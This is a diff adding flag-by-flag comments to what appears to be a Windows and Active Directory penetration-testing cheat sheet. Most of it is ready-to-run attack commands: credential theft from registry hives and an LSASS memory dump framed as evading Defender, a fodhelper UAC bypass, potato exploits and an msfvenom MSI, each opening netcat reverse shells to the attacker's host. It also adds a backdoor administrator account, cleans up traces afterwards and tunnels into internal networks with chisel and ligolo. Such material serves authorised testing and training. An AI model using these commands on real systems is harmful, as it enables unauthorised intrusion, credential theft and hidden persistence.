@@ -100,18 +100,36 @@ Run the scan to map every Windows and Active Directory service, saving all outpu
 ### 1.1 All-in-One TCP Pipeline (65,535-Port Discovery + Targeted Deep Scan)
 Scans all 65,535 ports at maximum speed, precisely extracts the **open** ports, and immediately launches the targeted deep scan (`-sC -sV`):
 ```bash
+#- nmap -p- : scans all 65,535 TCP ports
+#- --min-rate 5000 : sends at least 5000 packets per second (fast scan)
+#- -Pn : skips host-discovery ping, treats the host as up (Windows often blocks ICMP)
+#- awk ... /open/ : extracts only the open port numbers from the output
+#- paste -sd, - : joins the ports into a comma-separated list
+#- -sC : runs the default NSE scripts
+#- -sV : detects version and service on each port
+#- -oN scans/targeted.nmap : saves output in normal format to the file
 ports=$(command nmap -p- --min-rate 5000 -Pn $IP | awk -F'/' '/^[0-9].*open/{print $1}' | paste -sd, -) && [ -n "$ports" ] && nmap -sC -sV -p$ports -Pn -oN scans/targeted.nmap $IP
 ```
 
 ### 1.2 Quick TCP Scan (Top 1000 Ports)
 Optional quick scan on the most common ports for an immediate first look:
 ```bash
+#- -sC : runs the default NSE scripts
+#- -sV : detects version and service
+#- -Pn : skips host-discovery ping
+#- --min-rate 5000 : at least 5000 packets per second
+#- -oN scans/initial.nmap : saves output in normal format
 nmap -sC -sV -Pn --min-rate 5000 -oN scans/initial.nmap $IP
 ```
 
 ### 1.3 Targeted UDP Scan on Critical Windows Services
 Fast, interactive UDP scan on key Domain / AD services:
 ```bash
+#- sudo : the UDP scan (-sU) needs root to craft raw packets
+#- -sU : UDP scan
+#- -p 53,88,123,161,389 : key AD ports (DNS, Kerberos, NTP, SNMP, LDAP)
+#- -Pn : skips host-discovery ping
+#- -oN scans/udp.nmap : saves output in normal format
 sudo nmap -sU -p 53,88,123,161,389 -Pn -oN scans/udp.nmap $IP
 ```
 
@@ -476,20 +494,29 @@ copy \\$TUN0\share\nc.exe C:\Windows\Temp\nc.exe
 ```powershell
 # Information about the current account and enabled privileges
 #> The first command after a foothold: look for dangerous privileges (SeImpersonate, SeBackup) and the user's groups
+#- whoami /all : shows the SID, groups and all privileges of the current token
+#- whoami /priv : shows only the privilege list (enabled/disabled)
 whoami /all
 whoami /priv
 
 # System, architecture and installed hotfix information
 #> Exact version and installed patches: missing certain hotfixes enables known kernel exploits (e.g. potato/printnightmare)
+#- systeminfo : prints OS version, build, architecture and the list of installed hotfixes (KBs)
 systeminfo
 
 # Local users and groups
 #> Who the local admins and other users are: understand who's privileged and which accounts to target
+#- net user : lists the local user accounts
+#- net localgroup administrators : lists the members of the local Administrators group
 net user
 net localgroup administrators
 
 # Network connections and locally listening ports
 #> Ports listening only on localhost = unexposed internal services: candidates for port forwarding
+#- netstat -a : shows all connections and listening ports
+#- -n : addresses and ports in numeric form (no DNS resolution)
+#- -o : shows the PID of the process owning each connection
+#- findstr LISTENING : keeps only the ports in the listening state
 netstat -ano | findstr LISTENING
 ```
 
@@ -497,24 +524,35 @@ netstat -ano | findstr LISTENING
 ```powershell
 # 1. Credentials saved under Winlogon (Autologon in the Registry)
 #> Autologon stores username and password in cleartext in the registry: easy and surprisingly common loot
+#- reg query "...\Winlogon" : reads the autologon registry key
+#- findstr /i "Default..." : filters (case-insensitive) the values with default user, password and domain
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" | findstr /i "DefaultUserName DefaultPassword DefaultDomainName"
 
 # 2. Search for cleartext passwords in config files
 #> Search for "password" in config files (web.config, .xml, .ini): developers leave them there often
+#- findstr /s : recursive search through subfolders
+#- /i : case-insensitive
+#- password : the string to search; then the file patterns and folders to scan
 findstr /si password *.xml *.ini *.txt *.config C:\inetpub\ C:\Users\
 
 # 3. The user's PowerShell history (often contains commands with credentials)
 #> PowerShell history records every command typed: it sometimes includes passwords passed in cleartext
+#- (Get-PSReadLineOption).HistorySavePath : returns the path of the history file
+#- Get-Content ...ConsoleHost_history.txt : reads the history saved to disk
 type (Get-PSReadLineOption).HistorySavePath
 Get-Content C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 
 # 4. Unattended install credentials (Unattend.xml)
 #> Automated install files contain the local admin password (in base64): decode it
+#- type <file> : prints the contents of the install answer file
+#- 2>$null : suppresses the error if the file does not exist
 type C:\Windows\Panther\Unattend.xml 2>$null
 type C:\Windows\Panther\Unattended.xml 2>$null
 
 # 5. Dump the SAM and SYSTEM registry hives to extract local NTLM hashes:
 #> Export the registry hives to extract local NTLM hashes offline (local admin → Pass-the-Hash)
+#- reg save hklm\sam : saves the SAM hive (holds the NTLM hashes of local accounts)
+#- reg save hklm\system : saves the SYSTEM hive (holds the boot key needed to decrypt the SAM)
 reg save hklm\sam C:\Temp\sam.save
 reg save hklm\system C:\Temp\system.save
 # Then on Kali extract the hashes with: impacket-secretsdump -sam sam.save -system system.save LOCAL
@@ -524,10 +562,15 @@ reg save hklm\system C:\Temp\system.save
 ```powershell
 # Dump lsass.exe with procdump (without tripping Defender):
 #> LSASS keeps logged-in users' hashes and cleartext passwords in memory: dumping it is the jackpot
+#- procdump64.exe : signed Sysinternals tool (often not blocked by Defender)
+#- -ma : creates a full memory dump of the process
+#- lsass.exe : target process; then the path of the output .dmp file
 procdump64.exe -ma lsass.exe C:\Temp\lsass.dmp
 
 # Extract hashes and passwords from the dump (on Kali with pypykatz):
 #> Analyze the LSASS dump offline to extract NTLM, cleartext passwords and Kerberos tickets for lateral movement
+#- pypykatz lsa minidump : parses an LSASS minidump (Python reimplementation of mimikatz)
+#- lsass.dmp : the dump file to parse
 pypykatz lsa minidump lsass.dmp
 ```
 
@@ -560,16 +603,24 @@ If the user belongs to the local `Administrators` group but operates with a filt
 ```powershell
 # 1. Check the current token's integrity level:
 #> If you're admin but at "Medium" integrity, your token is filtered: you need a UAC bypass to use full privileges
+#- whoami /groups : lists the token's groups and integrity level (Mandatory Label)
+#- findstr /i "Mandatory" : keeps the Mandatory Level line (Medium/High/System)
 whoami /groups | findstr /i "Mandatory"
 
 # 2. Native UAC bypass via fodhelper.exe (no GUI prompt):
 #> fodhelper runs auto-elevated and reads this registry key: plant your command there and it runs at High Integrity
+#- reg add ...\command /d "<payload>" : writes the command to run into the key fodhelper reads
+#- /f : forces the write without asking for confirmation
+#- /v DelegateExecute : creates the empty value required to trigger the hijack
+#- fodhelper.exe : auto-elevated binary that runs the payload at High Integrity
 reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /d "C:\Temp\nc.exe $TUN0 $LPORT -e cmd.exe" /f
 reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v "DelegateExecute" /f
 fodhelper.exe
 
 # 3. Clean up the registry keys after execution:
 #> Remove the created key to avoid leaving obvious traces after getting the elevated shell
+#- reg delete ...\command : deletes the registry key created for the bypass
+#- /f : forces the deletion without asking for confirmation
 reg delete "HKCU\Software\Classes\ms-settings\Shell\Open\command" /f
 ```
 
@@ -582,16 +633,22 @@ If `whoami /priv` shows `SeImpersonatePrivilege` or `SeAssignPrimaryTokenPrivile
 ```powershell
 # --- GODPOTATO (Universal from Windows Server 2012 to 2022 / Windows 10-11) ---
 #> With SeImpersonatePrivilege (typical of service accounts) abuse token impersonation to become SYSTEM: the most universal
+#- -cmd "<command>" : command to run as SYSTEM after stealing the token
 .\GodPotato-NET4.exe -cmd "cmd.exe /c C:\Temp\nc.exe $TUN0 $LPORT -e cmd.exe"
 .\GodPotato-NET4.exe -cmd "net user hacker Password123! /add && net localgroup administrators hacker /add"
 
 # --- PRINTSPOOFER (Windows Server 2016 / 2019 / Windows 10) ---
 #> Same SeImpersonate privesc abusing the print spooler: `-i -c cmd.exe` gives an interactive SYSTEM shell
+#- -i : interactive mode (shell in the current console)
+#- -c "<command>" : command to run as SYSTEM
 .\PrintSpoofer64.exe -i -c cmd.exe
 .\PrintSpoofer64.exe -c "C:\Temp\nc.exe $TUN0 $LPORT -e cmd.exe"
 
 # --- JUICYPOTATO-NG (Modern, bypasses DCOM mitigations) ---
 #> Updated variant that bypasses recent DCOM mitigations: try it if GodPotato/PrintSpoofer fail
+#- -t * : tries both token-creation methods (CreateProcessAsUser and CreateProcessWithToken)
+#- -p "<program>" : executable to launch as SYSTEM
+#- -a "<args>" : arguments passed to the program
 .\JuicyPotatoNG.exe -t * -p "C:\Windows\System32\cmd.exe" -a "/c C:\Temp\nc.exe $TUN0 $LPORT -e cmd.exe"
 ```
 
@@ -601,6 +658,9 @@ If `whoami /priv` shows `SeImpersonatePrivilege` or `SeAssignPrimaryTokenPrivile
 ```powershell
 # 1. Look for unquoted service paths containing spaces:
 #> A path with spaces and no quotes, in a service started as SYSTEM: plant an intermediate .exe and it runs on restart
+#- wmic service get ... : lists name, path and start mode of every service
+#- findstr /i "Auto" : keeps only auto-start services
+#- findstr /i /v "C:\Windows\\" : excludes (/v) the system services under C:\Windows
 wmic service get name,displayname,pathname,startmode | findstr /i "Auto" | findstr /i /v "C:\Windows\\"
 
 # If the path is: C:\Program Files\My Service\service.exe
@@ -609,6 +669,12 @@ wmic service get name,displayname,pathname,startmode | findstr /i "Auto" | finds
 # 2. Check if a service binary is overwritable:
 #> accesschk shows where the Users group has write permissions: a writable service binary = SYSTEM on restart
 # Using Sysinternals' accesschk.exe:
+#- /accepteula : accepts the licence automatically (avoids the first-run prompt)
+#- -u : suppresses errors (cleaner output)
+#- -v : verbose output with detailed permissions
+#- -w : shows only objects with write permission
+#- -c : treats the name as a Windows service (with * = all services)
+#- "Users" : the account/group whose permissions to check
 accesschk.exe /accepteula -uvwc "Users" *
 accesschk.exe /accepteula -uwc "Users" "C:\Program Files\*"
 ```
@@ -619,15 +685,23 @@ accesschk.exe /accepteula -uwc "Users" "C:\Program Files\*"
 If both of these registry keys are set to `1`:
 ```powershell
 #> If both keys equal 1, any MSI package is installed as SYSTEM: trivial privesc
+#- reg query ...\Installer /v AlwaysInstallElevated : reads the policy value in HKCU and HKLM (both must equal 1)
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 
 # 1. On Kali generate a malicious MSI payload:
 #> Create an MSI installer that opens a reverse shell: it will run with the policy's elevated privileges
+#- -p windows/x64/shell_reverse_tcp : 64-bit reverse TCP shell payload
+#- LHOST / LPORT : IP and port your listener listens on
+#- -f msi : MSI installer output format
+#- -o privesc.msi : output file
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=$TUN0 LPORT=$LPORT -f msi -o privesc.msi
 
 # 2. On the target install the package (runs with SYSTEM privileges):
 #> Install the MSI silently: thanks to the Windows policy it runs as SYSTEM and you get the privileged shell
+#- /quiet : no user interaction during the install
+#- /qn : no graphical interface (no UI)
+#- /i : installs the given package
 msiexec /quiet /qn /i C:\Temp\privesc.msi
 ```
 
@@ -638,10 +712,15 @@ If the machine is domain-joined and protected by LAPS, the compromised user migh
 ```bash
 # From Kali with netexec:
 #> If you have the right to read LAPS, netexec shows you that machine's local admin password
+#- netexec ldap : uses the LDAP protocol against the target
+#- -u / -p : user and password to authenticate
+#- --laps : requests and extracts the readable LAPS passwords
 netexec ldap $IP -u $USER -p $PASS --laps
 
 # With pyLAPS:
 #> Alternative to extract LAPS passwords via LDAP that you have read rights on
+#- -d / -u / -p : domain, user and password
+#- --dc-ip : IP of the Domain Controller to query
 pyLAPS.py -d $DOMAIN -u $USER -p $PASS --dc-ip $DC_IP
 ```
 
@@ -651,6 +730,9 @@ pyLAPS.py -d $DOMAIN -u $USER -p $PASS --dc-ip $DC_IP
 ```powershell
 # Run winPEAS saving the colored output
 #> Automated enumeration that highlights privesc vectors in red/yellow: start from those instead of guessing
+#- quiet : does not print the banner (cleaner output)
+#- cmd : uses colors/format compatible with cmd.exe
+#- > C:\Temp\winpeas_out.txt : redirects output to a file to review at leisure
 .\winPEASany.exe quiet cmd > C:\Temp\winpeas_out.txt
 
 # --- WINPEAS VISUAL TRIAGE ---
@@ -1043,14 +1125,20 @@ impacket-wmiexec -k -no-pass target.$DOMAIN
 ```bash
 # 1. On Kali: start the Chisel server listening:
 #> Open the server side of the tunnel on your Kali box: the agent on the target will connect here (reverse)
+#- chisel server : starts the server side of the tunnel
+#- -p 8000 : port the server listens on
+#- --reverse : lets clients request reverse port forwards/socks (required for outbound pivoting)
 chisel server -p 8000 --reverse
 
 # 2. On the Windows target (reverse port forward a local port, e.g. 3389 or 8080):
 #> Forward one of the target's internal ports (e.g. RDP 3389) all the way to your Kali box, through the firewall
+#- chisel.exe client $TUN0:8000 : connects to the Chisel server on your Kali box
+#- R:3389:127.0.0.1:3389 : reverse forward — port 3389 on Kali forwards to the target's local 3389
 .\chisel.exe client $TUN0:8000 R:3389:127.0.0.1:3389
 
 # 3. Full SOCKS5 proxy toward the internal subnet:
 #> Sets up a SOCKS5 proxy: with proxychains you reach the whole internal subnet behind the target
+#- R:socks : opens a reverse SOCKS5 proxy on Kali (default port 1080) that exits through the target's network
 .\chisel.exe client $TUN0:8000 R:socks
 ```
 
@@ -1058,6 +1146,8 @@ chisel server -p 8000 --reverse
 ```powershell
 # On the Windows target: connect the agent to Kali
 #> The agent opens a tunnel to Ligolo: on the Kali side you create a tun interface and browse the internal network like a VPN
+#- -connect $TUN0:11601 : connects to the Ligolo proxy listening on your Kali box (default port 11601)
+#- -ignore-cert : skips verification of the proxy's self-signed TLS certificate
 .\ligolo-agent.exe -connect $TUN0:11601 -ignore-cert
 ```
 
@@ -1065,6 +1155,10 @@ chisel server -p 8000 --reverse
 ```powershell
 # Redirect traffic from port 8080 on the Windows machine to port 80 on Kali:
 #> Windows' built-in port redirection: useful for pivoting without loading external tools the AV would block
+#- portproxy add v4tov4 : creates an IPv4→IPv4 redirection rule
+#- listenport=8080 listenaddress=0.0.0.0 : port and address the target listens on
+#- connectport=80 connectaddress=$TUN0 : destination port and address to forward to
+#- portproxy show all : lists all active redirection rules
 netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=$TUN0
 netsh interface portproxy show all
 ```
@@ -1073,14 +1167,21 @@ netsh interface portproxy show all
 ```bash
 # --- Local Port Forwarding (remote port brought to local Kali) ---
 #> Requires OpenSSH Server running on the target (an optional Windows feature, common on modern Servers) or WSL: brings one of its internal ports to you with no chisel
+#- -L 8080:127.0.0.1:8080 : local (Kali) port 8080 forwards to 8080 as seen from the target
+#- -N : runs no remote command (tunnel only)
+#- -f : sends ssh to the background after authentication
 ssh -L 8080:127.0.0.1:8080 $USER@$IP -N -f
 
 # --- Dynamic SOCKS Proxy (full SOCKS tunnel over SSH) ---
 #> A single SSH tunnel becomes a SOCKS proxy into the whole network reachable from the target: zero extra tools on the target
+#- -D 1080 : opens a dynamic SOCKS proxy on local port 1080
+#- -N -f : no remote command, in the background
 ssh -D 1080 $USER@$IP -N -f                             # Use it with proxychains!
 
 # --- Remote Port Forwarding (Kali port exposed on the Target) ---
 #> Expose one of your services (e.g. a listener) on the target: useful when the target has to reach you
+#- -R 4444:127.0.0.1:4444 : port 4444 on the remote side forwards to local (Kali) 4444
+#- -N -f : no remote command, in the background
 ssh -R 4444:127.0.0.1:4444 attacker@$TUN0 -N -f
 ```
 
